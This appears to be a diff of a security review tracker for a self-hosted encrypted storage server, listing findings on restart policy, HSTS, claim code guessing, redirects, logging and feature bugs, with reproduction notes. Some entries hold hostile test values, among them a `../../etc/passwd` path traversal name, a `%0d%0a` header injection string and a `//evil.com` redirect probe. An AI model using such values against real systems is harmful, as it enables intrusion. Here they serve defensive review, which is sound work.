-- Relevance: Accept: operations, the deployment is not decided; low to medium for an unattended stone (proposal of 2026-12-03; the owner may overrule)
-- Where: accessories/podman/stone :1328 (`podman run -d`, no `--restart`, no `--health-on-failure`), :1564-1570 (unit: `Type=oneshot`, `RemainAfterExit=yes`, `Restart=on-failure` only retries the start); Containerfile HEALTHCHECK marks unhealthy, nothing acts on it
-- Reproduction: Would be confirmed by: `podman kill -s KILL stone`, wait, `stone status`: nothing starts it again. Not run.
-- To close it: `--restart=on-failure` on the run line (or a Quadlet unit).
-- Re-found in round 8 (R8-BBOX-2; the reviewer rated it Medium): `podman inspect` of a container started with the script's arguments shows `RestartPolicy=no` (CONFIRMED); the consequence is from reading (the reviewer could not kill the process from inside): after `start --no-wait` the systemd unit (`Type=oneshot`, `RemainAfterExit=yes`) stays 'active (exited)' whatever happens to the container, so a crash or OOM kill leaves the stone down until somebody runs `stone start`; only a reboot with linger starts it again. Fix named: `--restart=on-failure` (or `unless-stopped`) in the `podman run` of `stone` (`doStart`) and `eds.sh`, or a `Type=simple` unit which runs the container in the foreground. The status stays Accepted; the owner decision is the one flag.
-
-### R6-BBOX-9 / R8-BBOX-7: The README states the promise as an absolute ("Whoever runs the server sees only ciphertext"); the qualification is only in SECURITY.md
-
-- Severity: Low; SUSPECTED (read-only review, not run); regression of 960f410c
-- Status: Open. round 6 (read-only review, not run); regression of 960f410c
-- Regression of 960f410c: documentation: the sentence is new in the README rewrite (the README at bc13ac3b^ made no such claim); SECURITY.md :21, :70, :71, :490, :498 carry the qualification (a host operator who changes the stone or ends the TLS sees the plaintext), the README does not; the rule gives it to the change which wrote it
-- Scope: Docs
-- Relevance: Owner decision: the wording of the project's own promise (proposal of 2026-12-03; the owner may overrule)
-- Where: README.md :10-11 (and :28-29, the System Administrator paragraph); SECURITY.md :21, :70, :71, :490, :498; RUNNING.md ("the usual way": proxy, stone and TLS key on one host)
-- Reproduction: Read the files. Not run.
-- To close it: One qualifying sentence naming the host operator who changes the stone or ends the TLS (the owner's wording).
-- Re-found in round 8 (R8-BBOX-7): PoC: `pg_dump --data-only` of a PostgreSQL stone after creating Circle `SecretFamilyCircle`, file `SecretPlans.pdf` (`application/pdf`), account `alpha` and stone name `FamilyStoneName`: all five are readable in the dump, the content marker is not. README.md lines 11-13 and the diagram ('PostgreSQL: ciphertext, wrapped keys, seals') against SECURITY.md lines 16, 55-60, 486. Fix named (matched as Fix, one sentence): add 'names of rooms, files and accounts, sizes, times and who shares with whom are not hidden (SECURITY.md); in a chamber the file names are' and label the diagram 'ciphertext of the content'. The status stays Open (owner decision).
-
-### R6-BBOX-10 / R8-BBOX-3: The proxy templates add no HSTS header, although RUNNING.md and SECURITY.md say the proxy adds it
-
-- Severity: Low; SUSPECTED (read-only review, not run); regression of 703ce1c1
-- Status: Accepted (small groups: operations; documentation and templates only). round 6 (read-only review, not run); regression of 703ce1c1
-- Regression of 703ce1c1: documentation part only: no HSTS anywhere at bc13ac3b^ either, but 703ce1c1 added RUNNING.md :1193 and SECURITY.md :403 ("a proxy adds its own"), which make the proxy path rely on a header the templates (also touched by 6cdf603a) never set; the stone's own behaviour is independent; the owner decides whether it counts
-- Scope: Ops
-- Relevance: Accept: operations; a cheap fix of two templates (proposal of 2026-12-03; the owner may overrule)
-- Where: accessories/podman/stone helpProxy (nginx: no `add_header`, port 80 does `return 301`; Caddy: no `header Strict-Transport-Security`); SecureTransport (HSTS only when `request.isSSL()`); RUNNING.md :1193; SECURITY.md :403
-- Reproduction: Read the templates. Not run.
-- To close it: Add `add_header Strict-Transport-Security "max-age=31536000" always;` to the nginx block and the `header` line to the Caddy block.
-- Re-found in round 8 (R8-BBOX-3; CONFIRMED by reading): RUNNING.md (about line 1274) tells the operator to add `Strict-Transport-Security` at the proxy, and neither sample has it (no occurrence in `stone help proxy`); the stone itself sends it on HTTPS answers only (confirmed: an HTTPS answer has `max-age=31536000`, the plain answer to the proxy has none). Fix, two lines: `header Strict-Transport-Security "max-age=31536000"` in the Caddy sample, `add_header Strict-Transport-Security "max-age=31536000" always;` in the nginx 443 server block.
-
-### R6-BBOX-11: The storage ceiling does not know the disk: the default of 250 GiB is above a small volume, and PostgreSQL then fails everything
-
-- Severity: Low; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Open. round 6 (read-only review, not run)
-- Scope: Ops
-- Relevance: Owner decision: the default value for a group with no operations person; an accident, not an attack, but a full disk stops the logins too (00ae132a only moved the check, it did not change the default) (proposal of 2026-12-03; the owner may overrule)
-- Where: SchemaManager.java :157-173 (250 GiB when `eds.data.max.total.size` is 0); StandardSetting.STREAM_MAX_OBJECT_SIZE (1000 MiB); no per-Member quota; RUNNING.md :299, :330
-- Reproduction: Would be confirmed by: a PostgreSQL volume smaller than 250 GiB, fill it with uploads of 1000 MiB. Not run.
-- To close it: Ask for the volume size at `stone init`, or say in `help postgresql` that the ceiling must be set.
-
-### R6-BBOX-14 / R8-AUTHZ-4: An operator-chosen claim code is only length-checked, and claims are guessed at passphrase speed on an unclaimed stone
-
-- Severity: Info; SUSPECTED (read-only review, not run); regression of 04298471
-- Status: Accepted (documented: 82078a19; a configured claim code is only length-checked and the claim costs one passphrase derivation per guess)
-- Regression of 04298471 (also 19ebef5f, 1d088f34): the claim code does not exist at bc13ac3b^ (anyone could claim a fresh stone, ACCESS-4), so the net effect is far better; the weak check (`ClaimCode.validate`: MIN_LENGTH 16, no entropy test) and the unclaimed refusal path (`refused()`: only the passphrase cost, no per-name delay, MasterKeyManager :887-889; the delay is in the claimed branch :893) are new with 04298471; the owner decides whether it counts
-- Scope: Backend
-- Relevance: Accept: documented limit; the operator names the code
-- Where: ClaimCode.java :63, :159 (MIN_LENGTH 16); MasterKeyManager.java :887-889 (`refused`), :893
-- Reproduction: Would be confirmed by: `EDS_CLAIM_CODE=aaaaaaaaaaaaaaaa` on a public unclaimed stone, then guess. Not run. The default code is random (128 bit).
-- To close it: Run a configured code through the EntropyVerifier, or say "random only" in the help.
-- Re-found in round 8 (R8-AUTHZ-4; SUSPECTED, not exercised because the test stone ignores the code): the same. New facet: the guesses are answered as a login of an unknown account after one derivation each, and the login delay is kept by name and source, so a guesser who varies the name is not slowed. Fixes named: run the code through `EntropyVerifier.verifyMasterKeySource` at start, or count wrong codes per source. The status stays Accepted.
-
-### R6-BBOX-17: `stone start` removes any stopped container with the container name
-
-- Severity: Info; SUSPECTED (read-only review, not run); long-standing (the regression check found no change of ours as the cause)
-- Status: Accepted (small groups: operations; the name is the stone's own (`STONE_NAME`)). round 6 (read-only review, not run)
-- Scope: Ops
-- Relevance: Accept: operations (proposal of 2026-12-03; the owner may overrule)
-- Where: accessories/podman/stone :1318 (`podman rm "${name}"`, no label check)
-- Reproduction: Read the script. Not run.
-- To close it: Remove only a container with the EDS label.
-
-### R7-HTTP-2: A body refused by BodyLimit or BodyReceiver may carry the header `Connection: close` twice
-
-- Severity: Info; CONFIRMED by the reviewer's request, the layer not traced
-- Status: Accepted (cosmetic: a second `Connection: close` line on a refused body; which layer writes it was not run; if it exists it comes from BodyReceiver, 996f91e0). round 7
-- Scope: Backend
-- Relevance: Accept: cosmetic; a duplicate `Connection: close` does not change what a client does (proposal of 2026-12-04; the owner may overrule)
-- Where: BodyLimit.java:212 (`putHeader(CONNECTION, "close")`) and BodyReceiver.java:299 (`answer.header`)
-- Reproduction: Send a body over a limit and read the answer's headers.
-- To close it: Write the header in one place.
-
-### R7-BBOX-2: The security-header filter of the web app is also wired in the stone-only build
-
-- Severity: Info; CONFIRMED
-- Status: Accepted (inert: the stone-only build has no web app, so the filter only decorates the stone's own 404 page). round 7
-- Scope: Backend
-- Relevance: Accept: inert; nothing is served there (proposal of 2026-12-04; the owner may overrule)
-- Where: eds-quarkus/src/main/resources/application.properties :142-149 (`quarkus.http.filter.pwa.matches=/(?!api/|q/).*`)
-- Reproduction: `GET /` on the stone-only jar: the 404 page carries the web app's CSP.
-- To close it: Nothing; or limit the filter to the build with the web app.
-
-### R8-FEAT-8: Entries of a kind which a replaced declaration no longer has can be neither changed, removed nor pruned
-
-- Severity: Low; CONFIRMED (PoC); long-standing (class D: the Fixed row's title still listed it)
-- Status: Accepted (written limit, cce255e5: FEATURES.md, features.md and openapi.json say that entries of a kind a replaced declaration drops are stranded in every Circle with the feature; a stranded entry cannot be changed, removed or pruned by its own kind, but is removed with its still-declared parent, and revives when the kind is declared again; a pin test in FeaturesTest). round 8. db3c8760's message says "(d) a replaced declaration which drops a kind ... stay as the written limits"; the dropped Fixed row R5-FEAT-5 / R6-FEAT-4 still named it in its title. It is carried here as a row (or the limit is written into FEATURES.md); no model change
-- Scope: Backend
-- Relevance: Accept: the limit is written (decided 2026-12-05 with the baseline; the owner may still choose to let the author or the Administrators remove an entry of an undeclared kind: about 10 lines in `FeatureManager.kind`, no model change); needs a hostile or careless Stone Administrator, or an older stone with an older declaration (the documented case)
-- Where: FeatureManager.java :734-740 (`kind`, called by `changeEntry`, `removeEntry`, `closeEntry` with the stored entry's kind), `prune` (walks declared kinds only)
-- Reproduction: `features/t16.py`-style session (feature `kk`, kinds `note` and `tmp` with `age:1`): after replacing the declaration without `tmp`, `DELETE` of an own `tmp` entry answers 406 "declares no kind 'tmp'", change the same, the entry is still listed, and its `age:1` pruning stops. Only removing the parent or the whole feature from the Circle removes it.
-- To close it (option, not decided as needed): Let the author or the Administrators remove an entry whose kind is no longer declared (`FeatureManager.kind` :734-740); prune undeclared kinds never. No model change. Done instead: the limit is written in FEATURES.md and features.md (cce255e5).
-
-### R8-FEAT-5: `keep: member` and `member-about` let a Member replace their entry whatever the kind says about change and remove
-
-- Severity: Low; CONFIRMED (PoC); long-standing
-- Status: Open. round 8
-- Scope: Backend
-- Relevance: Owner decision: which rule wins, `keep: member` (one entry per Member, replaced by the next add) or `change` and `remove` (proposal of 2026-12-04; the owner may overrule); no shipped kind combines `keep: member` with change and remove for nobody (`confirmation` has `remove: author`)
+- Severity: Low
+- Status: Open
+- Relevance: Owner decision
 - Where: FeatureManager.java :411-419 (`addEntry`) and :857-879 (`replace`: checks `refuseClosed(own)` only, never `kind.change()` or `kind.remove()`)
 - Reproduction: `features/t14.py`: kind `vote` with `keep: member, change: [], remove: []`: `PUT` of the entry answers 405 "Nobody may change", `DELETE` 405 "Nobody may remove", but `POST` of a new `vote` with another content answers 200 "replaced" (same entry id, content now "no"). A kind declared immutable is mutable by its author; a client which relies on the declaration for a vote or a receipt is misled.
 - To close it: In the replace path require that `change` allows the author (or refuse the replace and say that `keep: member` implies that the author may change), and let `FeatureDeclaration` refuse `member` and `member-about` kinds which declare `change: []`.
+- 2026-12-10: see R9-FEAT-4 (a)
 
-### R8-DATA-4: Concurrent changes of the keys or the passphrase of one account answer 401 "Cannot authenticate" for a right passphrase
+#### REV3-10: `@SuppressWarnings` remains in main code and tests, against the owner rule of none: 80 annotation lines (25 main, 55 test; 85 keys of rule and site) of 116 (36 removed, counted again in the source after the review of 2026-12-09; the commit message of inc26 says 39 of 119 and is off by one or two), each named with its reason in `eds-core/src/test/resources/allowed-suppressions.txt` (59 lines); `NoSuppressionsTest` fails on a new one and on a stale entry and pins the Sonar exclusions in the poms
 
-- Severity: Low; CONFIRMED (PoC); long-standing (the round-1 tree had the same answer for `updateMember`; `rotateKeys` copies it; the first choice of cd8fd0bb adds one more way in, which is not a regression)
-- Status: Accepted (owner, 2026-12-07). round 8. Written in `SECURITY.md`, "Accepted limits, gathered". The design review of 2026-12-07 rejected SERVICE_BUSY: in the usual case (the passphrase was changed by the other request) a retry with the old passphrase is refused again, so "try again" would send the client into a second 401; the test `AbstractRotationLockOrderTest:790` pins the 401; only a rekey with an unchanged passphrase is truly retryable.
-- Scope: Backend
-- Relevance: Accept: a rare race of two requests on one account at the same moment; nothing is changed and nothing is revealed
-- Where: AbstractManager.java :533-547 (`lockAndRereadMember` returns false when the salt or keys changed meanwhile); ProcessMemberManager.java :633-635 (`updateMember`), :780-782 (`rotateKeys`); the first choice (cd8fd0bb) is one more way into the same branch
-- Reproduction: `data/t6.py` (two stones, `POST /members/rotateKeys` in parallel for 45 s): 39 of 78 answered `returnCode 401 "Cannot authenticate the Account from the given Credentials."` though the passphrase was right and the account not locked; `t4.py` A: two first choices at once, the loser gets the same 401 (the winner's passphrase is the only one that works afterwards, as designed). The refusal is right, the text is not: the user may believe the passphrase is wrong, a client may count it as a failed login. It does not count against the lockout (raised after the check).
-- To close it: Answer these with SERVICE_BUSY: 'the account was changed at the same moment, try again' (`updateMember`, `rotateKeys`, the first choice).
+- Severity: Low
+- Status: Partly (inc26, 2026-12-08: 38 of 118 markers removed, a ratchet test; the Sonar scan of 2026-12-09 reported no new violation in it); rest: `java:S3437` x16 and `java:S4926` (the Serializable decision), `java:S2925` x8 (Awaitility), the others each with a written reason
+- Relevance: Fix if cheap
+- Where: `eds-core/src/test/resources/allowed-suppressions.txt` (the list), `NoSuppressionsTest`; main: eds-api (`java:S3437` x16, `java:S4926`), EncryptedDataStore, SchemaManager.java, MasterKey.java (`awaitFetch`, `URLCONNECTION_SSRF_FD`), HybridKem, ProcessTrusteeManager, UploadDataManager, BodyCounter
+- To close it: the decision on the Serializable classes of eds-api (16 + 1), a way to write the 8 waits of the tests without `java:S2925`; a suppression is added only with the owner's approval and written in `allowed-suppressions.txt` (the line for ITERATIONS.md is still to be written).
 
-### R8-BBOX-4: With a certificate and EDS_PUBLIC_HOST, a plain-HTTP API request is answered 308 after its body (the passphrase) was sent in the clear, and the client repeats it over HTTPS without any sign
+#### R4-3: The stone starts on a version 4 database whose id columns are still INTEGER (made before DATA-5): the start compares the version number only; the failure is visible (an error on the first id above 2^31), nothing is corrupted (REVIEW.md 9.3)
 
-- Severity: Low; CONFIRMED (PoC); the design of 703ce1c1 (OPS-1), which did not exist at the round-1 tree (plain HTTP was served then, so it is not worse than before, but our new feature carries it)
-- Status: Accepted (owner, 2026-12-07): the body is sent before the stone sees the request; clients use the https URL (RUNNING.md, EDS_PUBLIC_HOST). Before: Open. round 8
-- Scope: Backend
-- Relevance: Accept (owner, 2026-12-07; was Fix if cheap). Earlier: Fix if cheap: 426 for `/api/` on the plain port in every mode (proposal of 2026-12-04; the owner may overrule); needs a client with a plain URL and an on-path observer for the first request
-- Where: TransportPolicy.java, SecureTransport.java (703ce1c1); application.properties and RUNNING.md (the description of the default)
-- Reproduction: TLS stone with `EDS_PUBLIC_HOST=stone.example.com:8443`: `POST /api/v1/members/login` over plain HTTP answered `308 Permanent Redirect`, location `https://stone.example.com:8443/api/v1/members/login`; the first POST had already carried the passphrase. Without a public host the stone answers 426 for everything. The target is never taken from the Host header, an absolute-form target or `X-Forwarded-Proto` (checked, `//evil.com` stays on the configured host).
-- To close it: Answer 426 for `/api/` on the plain port in every mode; redirect only GET and HEAD of the Rune paths. This is also part 2 of the round-8 HTTP-9 observation (see R8-HTTP-9).
-
-### R8-BBOX-8: An anonymous client can fill the rotating log with one INFO line per request and push the claim code banner out
-
-- Severity: Low; SUSPECTED (measured: 200 anonymous `POST /version` added 201 log lines; the rotation was not run to the end because of the bounded-load rule); long-standing (R6-HTTP-11 only counts the lines)
-- Status: Accepted (small groups: needs a few hundred thousand anonymous requests; the claim code of an unclaimed stone is printed once at start). round 8
-- Scope: Backend
-- Relevance: Accept: low likelihood, no data at risk (proposal of 2026-12-04; the owner may overrule)
-- Where: CommonService (`<endpoint> completed in ... ms` / `rejected: no Session token` at INFO for every request); `stone` (`QUARKUS_LOG_FILE_ROTATION_MAX_FILE_SIZE=10M`, `MAX_BACKUP_INDEX=5`)
-- Reproduction: About 100 bytes a request give some 600,000 requests for the whole rotation. The claim code of a stone which is not claimed yet is printed once at start and `masterkey load` reads it with `podman logs`, which would not show it any more: the operator would have to restart the stone for a new one. Evidence of earlier events (a pattern of wrong logins, a recovery warning) is pushed out the same way.
-- To close it: Log anonymous and rejected requests at DEBUG, or only warnings and a once-a-minute summary; or let the stone give the claim code again through a status request instead of the log.
-
-### R8-BBOX-9: `Content-Disposition` `filename=` keeps path separators and percent sequences of the Data Object name (`../../etc/passwd`, `%0d%0aX: y`, `na;me=x`)
-
-- Severity: Info; CONFIRMED (PoC); long-standing (the code is at the round-1 tree)
-- Status: Accepted (negligible: browsers and curl sanitise the name; only a hand-written client which trusts `filename=` is exposed; the `filename*=UTF-8''...` part is encoded correctly and control and bidi characters are refused by the name rule, so there is no header injection). round 8
-- Scope: Backend
-- Relevance: Accept: negligible: browsers and curl sanitise the name; only a hand-written client which trusts `filename=` is exposed; the `filename*=UTF-8''...` part is encoded correctly and control and bidi characters are refused by the name rule, so there is no header injection (proposal of 2026-12-04; the owner may overrule)
-- Where: DataService content response, ContentPolicy.java :73 (the builder of the plain `filename=`)
-- Reproduction: Names `../../etc/passwd`, `%0d%0aX: y` and `na;me=x` are served as `filename="../../etc/passwd"`, `filename="%0d%0aX: y"`; the quote and the backslash become `_`.
-- To close it: In the plain `filename=` fallback replace `/`, `\`, `%` and `;` too, or send only `filename*`.
-
-### R8-FEAT-10: A duplicate key in a feature declaration is silently resolved (the last one wins), and `keep: "age:+5"` and rule names in any case are accepted
-
-- Severity: Info; CONFIRMED (PoC); long-standing (the reviewer rated it Low)
-- Status: Accepted (small groups: only the Stone Administrator writes declarations; nothing is lost, the declaration says what the last key says). round 8
-- Scope: Backend
-- Relevance: Accept: small groups: only the Stone Administrator writes declarations; nothing is lost, the declaration says what the last key says (proposal of 2026-12-04; the owner may overrule)
-- Where: FeatureDeclaration.parse / readObject (Parsson accepts duplicate keys; `Long.parseLong` takes a plus sign); FEATURES.md ("Unknown fields are refused, so a mistyped rule is never silently no rule")
-- Reproduction: `{"kinds":{"k":{"add":"WRITE",...},"k":{"add":"READ",...}}}` is accepted ("replaced") and the second wins; the same session accepted `keep: "age:+5"` and rule names `"AUTHOR"`, `"Adders"`.
-- To close it: Read with strict duplicate keys (a second pass), and parse the number of `keep` with digits only.
-
-### R8-FEAT-12: The REST API has no quota or rate per Member for entries; the stone-wide ceiling is the only bound
-
-- Severity: Info; SUSPECTED (a disk was not filled); long-standing; documented as open (FEATURES.md :575), had no row
-- Status: Accepted (documented open decision; needs a hostile Member; the ceiling bounds the storage). round 8
-- Scope: Backend
-- Relevance: Accept: documented open decision; needs a hostile Member; the ceiling bounds the storage (proposal of 2026-12-04; the owner may overrule)
-- Where: FEATURES.md "Open decisions" (:575); only the socket has budgets (`SocketHub` ENTRY_BURST, ENTRY_RATE); `StorageCeiling`
-- Reproduction: A Member with READ (`track`, `position`, `receipt` kinds are `add: READ`) or WRITE can fill the stone's storage ceiling with entries through REST; every Circle then gets INSUFFICIENT_STORAGE. Listed for the severity weighing; see also R6-DATA-10 and R6-BBOX-11.
-- To close it: A per-Circle and per-Member count or byte limit per kind (the parked limits of 2000 entries a day, 500 events, 60 track points an hour are in "Owner decisions waiting").
-
-### R8-FEAT-13: Small items of the feature code: the name length counts UTF-16 units; `?after=abc` answers an empty 404; the unknown kind is echoed; a folder named like a feature the stone does not offer yet
-
-- Severity: Info; CONFIRMED where tested; long-standing (items 4 and 5 of the report are in INPUT-12 and R5-FEAT-6)
-- Status: Accepted (cosmetic or needs an install order which the stone does not control). round 8
-- Scope: Backend
-- Relevance: Accept: cosmetic or needs an install order which the stone does not control (proposal of 2026-12-04; the owner may overrule)
-- Where: FeatureManager.name; the query parsing of the entry listing; the error for an undeclared kind; the folder rule of the feature folders
-- Reproduction: (1) An entry name is counted in UTF-16 units against "75 characters" (37 emoji pass, 38 are refused; `features/t5.py`). (2) `?after=abc` and other non-numeric query values answer an empty 404 body instead of a JSON 406 (`t6.py`; the class of R5-HTTP-7). (3) The error for an undeclared kind echoes the kind as sent, up to the body limit (a 500-character kind came back whole). (6) A folder named like a feature which the stone does not offer yet (`.chat`) can be made by any WRITE Member; the Circle Administrator then cannot switch the feature on until it is renamed ("The Circle has something named ... already").
-- To close it: Count code points; answer a JSON 406 for a non-numeric query value; cut the echoed kind; refuse a name which a feature of a later stone would take, or write it down.
-
-### R8-HTTP-7: A WebSocket gets no close frame when the stone stops
-
-- Severity: Info; CONFIRMED (PoC); long-standing
-- Status: Accepted (small effect: Rune reconnects). round 8
-- Scope: Backend
-- Relevance: Accept: small effect: Rune reconnects (proposal of 2026-12-04; the owner may overrule)
-- Where: quarkus.shutdown.timeout=30S; SocketHub.shutdown() (@PreDestroy)
-- Reproduction: `http/shut.py`: one idle authenticated WebSocket and one stalled upload, SIGTERM: a new request during the wait is answered with `connection: close`, the stalled upload keeps the stop at the full 30 s ("Timed out waiting for graceful shutdown, shutting down anyway", logged at ERROR), and the WebSocket was dropped after 30 s without a close frame (EOF). The documents say an idle WebSocket does not count as a request, which is right for the timer, but the client is told nothing.
-- To close it: Close the connections with 1001 or 1013 at the start of the shutdown (the hub already has `closeNow`).
-
-### R8-HTTP-9: Browsers rarely offer the post-quantum hybrid group, so Rune sessions use classical secp384r1 (the stone and Tolk use the hybrid)
-
-- Severity: Info; CONFIRMED (PoC); long-standing; part 1 of the report finding (part 2, the redirect after a body was sent, is R8-BBOX-4)
-- Status: Accepted (hardening: content is encrypted by the chamber clients, only the Session token and metadata travel under TLS alone). round 8
-- Scope: Backend
-- Relevance: Accept: hardening: content is encrypted by the chamber clients, only the Session token and metadata travel under TLS alone (proposal of 2026-12-04; the owner may overrule)
-- Where: application.properties (quarkus.tls.stone); the browser's own TLS stack
-- Reproduction: With a certificate: plain requests get 308 to `https://EDS_PUBLIC_HOST/...` (a path with characters outside \x21-\x7E gets 426), HTTPS answers carry `Strict-Transport-Security: max-age=31536000` (no includeSubDomains), HTTP/2 works, TLS 1.0 and 1.1 are refused, TLS 1.2 offers only ECDHE and DHE suites (some CBC-SHA, all rated A by nmap), TLS 1.3 with secp256r1 only. Data in transit recorded today can be read later if the key exchange is broken.
-- To close it: Nothing to do in the stone: since 066ba0e9 it offers SecP384r1MLKEM1024 and secp384r1 over TLS 1.3 only. Browsers will offer the hybrid when they ship it.
-
-### R8-HTTP-10: No `Retry-After` on any 503 answer (the body gate, the stream places, SERVICE_BUSY)
-
-- Severity: Info; CONFIRMED (PoC); long-standing for the stream places, the body gate (996f91e0) adds one more place
-- Status: Accepted (low value: the answers say "try again shortly"). round 8
-- Scope: Backend
-- Relevance: Accept: low value: the answers say "try again shortly" (proposal of 2026-12-04; the owner may overrule)
-- Where: BodyReceiver.refuse(), StreamLimit busy answers, FailureMapper (SERVICE_BUSY)
-- Reproduction: The 503 of R8-HTTP-1 and the busy answers of the streams carry no `Retry-After`, so a client or a proxy with health checks has no hint.
-- To close it: Add `Retry-After` with a few seconds to the 503 answers.
-
-### R8-HTTP-11: A refused upload or thumbnail request does not carry `Connection: close`: the connection stays open and swallows the unread body
-
-- Severity: Info; CONFIRMED (PoC; an observation); long-standing
-- Status: Accepted (no thread is held (the HTTP layer drains the body); only a descriptor, which the idle timeout ends). round 8
-- Scope: Backend
-- Relevance: Accept: no thread is held (the HTTP layer drains the body); only a descriptor, which the idle timeout ends (proposal of 2026-12-04; the owner may overrule)
-- Where: DataService.uploadContent; BodyLimit.check (uploads skip the pre-check)
-- Reproduction: An unauthenticated `PUT /data/{id}/content` with `Content-Length: 900000000` is answered at once (406 for a bad id, 401 without a Session) without reading the body; the connection stays open and swallows what is sent (a second request on it got no answer in 3 s).
-- To close it: `Connection: close` on the refusal, as `BodyLimit` does for its own refusals (see R7-HTTP-2 for the double header there).
-
-### NAMES-CHAMBER-1: A chamber name is checked by no rule of the stone; Rune checks it, Tolk the dot rule only
-
-- Severity: Low; found while designing Wave 2 names (not a review finding)
-- Status: Accepted (owner, 2026-12-07): accepted for the stone. Done on 2026-12-08: Rune checks the plain name before `protectName` with the rule of the stone (hidden text, marks, tags, characters the stone refuses, nothing visible, and the length the stone allows for the sealed name: 512 characters, about 314 bytes of the name), the Unicode spaces are trimmed with the stone's set and a run of spaces is one space; the stone's `NameRule` and Rune's `name-rules.ts` share one vector file, `name-vectors.txt` (the stone's test reads it too, the stone is the reference). Left: Tolk checks the dot rule only (also in chambers); the Name Key (made by the client from NFC and lower-case) does not know look-alikes, so in a chamber `rn` and `m` are two files. The stone sees only ciphertext of a chamber name, so it can check none of the rules for it. Rune's refusals are new for names which were accepted before (a file name with a stray joiner, a tag or a fifth mark); a name another client wrote is shown as written, with U+FFFD for what Rune refuses
-- Scope: Rune (and Tolk)
-- Relevance: Accept (owner, 2026-12-07; was Fix if cheap). Earlier: Fix if cheap: a name in a chamber needs write access to that room; the groups are small and trusted
-- Where: eds-quarkus/src/main/webui/src/e2e/name-rules.ts, name-vectors.txt, names.ts (`protectName`); eds-cli/internal/service/files.go (`CheckName`)
-- Also in Rune: `account.ts:52` finds an existing account by `toLowerCase`, while the stone now finds it by the full fold (`ß`, `ı`); the generated `Sanity.ts` carries the old OpenAPI text until it is generated again; `messages.json` maps "The name of the Data Object is invalid" to "at most 75 characters" although the data-name limit is 512 (found by the review of 2026-12-08, not caused by it); the browser's Unicode tables differ from the JDK's by engine and version, the stone answers `NO_CHARACTER` in a room and is the authority.
-- To close it: the Name Key from the skeleton with the table of the stone (`name-confusables.txt`) and, if the owner wants it, Tolk with the same rule (a shared vector file exists; owner question in "Owner decisions waiting").
-
-### ACCESS-1c: Tolk's TUI offers every key and the settings edit to every administrator
-
-- Severity: Info; found while closing the Rune half of the same finding (the stone's refusal was never in question)
-- Status: Accepted (small groups: the stone refuses, nothing is at risk; proposal, the owner may overrule)
-- Scope: Tolk
-- Relevance: Accept
-- Where: eds-cli/internal/tui (rooms.go, the settings screen)
-- To close it: offer the keys by trust level and by the Stone Administrator mark, as Rune does in `src/access-rules.ts` (`managesRoom`, `mayChangeStone`).
-
-### CLIENT-BUSY-2: What the repeat of a busy answer in Rune and Tolk does not cover
-
-- Severity: Info; the repeat itself (a read, a delete, a token, the thumbnail once, `fetchTrustees`; two repeats, 0.5 to 1.5 s then 1 to 3 s, worst case 4.5 s) is done on 2026-12-08 with a shared table `busy.json`
-- Status: Accepted (small groups: client behaviour under a busy stone; proposal, the owner may overrule)
-- Scope: Rune (and Tolk)
-- Relevance: Accept
-- Where: eds-quarkus/src/main/webui/src/busy.ts, busy.json, media.ts; eds-cli/internal/client/busy.go
-- What is not covered: the repeat is tested by fakes only (no client load test exists, the flow meets no busy answer, no browser saw it: paused downloads, `<img>` loads are not repeated); only seven sentences of the stone are matched, the "try again later" ones (the invitation limit) stay English, and the pattern matches the sentence of the starved pool without it being in the list of tested sentences; a quick retry of a chamber upload waits for the background removal of the failed one, and after a log out the removal can't be made and the empty entry stays (written in the JSDoc of `upload`); a chunked 200 of `fetchTrustees` is parsed twice and a `Request` object as input loses its own signal (no live case); the jitter uses `Math.random` and `rand.Float64`, which Sonar (`S2245`, `G404`) may want marked as reviewed, it is not a security value.
-- A rule to keep: a write is added to `busy.json` only when sending it twice has the same effect, never on the strength of "nothing was changed" alone (written in `RUNE.md` and `TOLK.md`).
-
-### R5-DATA-2d: Three paths still meet a row which another request removed meanwhile
-
-- Severity: Info; read from the code while fixing the removed Trustee row (the copy and move source Trustee row, the rekey, the rotation request and the external key are fixed on 2026-12-08)
-- Status: Accepted (small groups: rolled back, nothing damaged, a window of milliseconds; proposal, the owner may overrule)
-- Scope: Backend
-- Relevance: Accept
-- Where: `FeatureManager.circleSecret(trustee)` (the read path, a plain read of the Trustee row); `lockAndMarkCircles` (a stale-row failure answers 503); `CommonDao.removeSession(entity)` for the callers other than the login: two logouts of one Session, or a logout and the removal of an expired Session, answer the stale-row 503
-- To close it: the same catch as `refreshTrustee` (the answer `NO_LONGER_PERMITTED`) or the hold of the row, in each; or leave it: each ends as a busy answer and a retry works.
-
-### R5-DATA-7b: A skipped mark of damage raises no alarm
-
-- Severity: Info; the false FAILED mark of the sanity check (the job, a download, the inline fetch, the rotation) is fixed on 2026-12-08: the result is written only for the checksum which was read and never over a mark which came meanwhile; the owner default stays: no healing by a pass or a stream, the fetch of inline content heals as before
-- Status: Accepted (small groups: the next download marks it; proposal, the owner may overrule)
-- Scope: Backend
-- Relevance: Accept
-- Where: ShareBean.markDamaged (the false return conflates skipped, replaced and a mark which threw); RotationDao.markFailedOnKey (the Javadoc names the residual: an upload in flight across the start of a rotation)
-- What: a download of damaged content whose mark is skipped or fails no longer raises `SanityReport.failedTotal` (the in-memory alarm and the health state), where it did before although nothing was stored; the next download of the object marks it. Written in `SECURITY.md` and `PLAN.md` ("Reporting"). Not tested on PostgreSQL by a run (the predicate re-evaluation after a lock wait was read and tried by hand on PostgreSQL and H2).
-- To close it: count the skipped mark in its own counter if the owner wants to see it.
-
-### R6-HTTP-8b: The thumbnail path takes an upper-case path id raw
-
-- Severity: Info; found by the review of the fix of the finding it is named after (the Session is verified before a query; the Circle is told for an upload to an upper-case id too; both fixed on 2026-12-08)
+- Severity: Low
 - Status: Open
-- Scope: Backend
-- Relevance: Fix if cheap: a one-line change in two routes; nothing is leaked or lost, the thumbnail of an object whose id is written in upper case is not found
+- Relevance: Owner decision
+- Where: SchemaMigrations.java :52 (a found version equal to the current one is accepted); SchemaManager.java :278-281
+- To close it: Accept; or inspect the id column types at the start and refuse a database whose ids are INTEGER (a few lines, H2 and PostgreSQL catalog queries).
+
+#### R4-4: During a mixed restart a stone from before DATA-5 (two-int advisory lock form, `objsubid = 2`) and one after it (bigint form, `objsubid = 1`) take different PostgreSQL lock spaces, so both can run the same claim (rotation, sanity check, MasterKey job) for a moment: duplicated work, not corruption (REVIEW.md 9.3)
+
+- Severity: Low
+- Status: Open
+- Relevance: Owner decision
+- Where: PostgresClaims.java (`pg_try_advisory_lock(?, ?)` with `objsubid = 2` replaced by `pg_try_advisory_lock(?)` with `objsubid = 1` in 89f1862a)
